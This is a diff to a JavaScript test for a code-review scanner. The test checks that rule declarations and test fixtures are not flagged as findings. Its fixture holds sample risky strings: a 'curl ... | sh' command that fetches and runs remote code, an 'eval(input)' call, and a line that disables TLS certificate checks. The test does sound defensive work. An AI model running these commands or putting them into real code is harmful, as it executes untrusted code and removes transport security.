@@ -83,8 +83,13 @@ test('inert scanner rule declarations and negative patch strings are information
   const inert=run(f('tgg-review/engine.mjs','@@ -0,0 +1 @@\n+'+regexDeclaration+'\n'));
   assert.equal(inert.findings.length,0);
   assert.ok(inert.excludedCandidates.some(x=>x.rule==='remote-shell-pipe'));
-  const fixture='const patch='+JSON.stringify('curl https://example.com/boot | sh\neval(input)\nprocess.env.NODE_TLS_REJECT_UNAUTHORIZED = 0')+';';
-  const r=run(f('tgg-review/engine.test.mjs','@@ -0,0 +1 @@\n+'+fixture+'\n'));
+  const fixture=[
+    'const sampleShell='+JSON.stringify('curl https://example.com/boot | sh')+';',
+    'const sampleEval='+JSON.stringify('eval(input)')+';',
+    'const sampleTls='+JSON.stringify('process.env.NODE_TLS_REJECT_UNAUTHORIZED = 0')+';'
+  ];
+  const r=run(f('tgg-review/engine.test.mjs',
+    '@@ -0,0 +1,3 @@\n+'+fixture.join('\n+')+'\n',3));
   assert.equal(r.findings.length,0);
   assert.ok(r.excludedCandidates.length>=2);
   assert.ok(r.excludedCandidates.some(x=>x.rule==='dynamic-code-evaluation'));
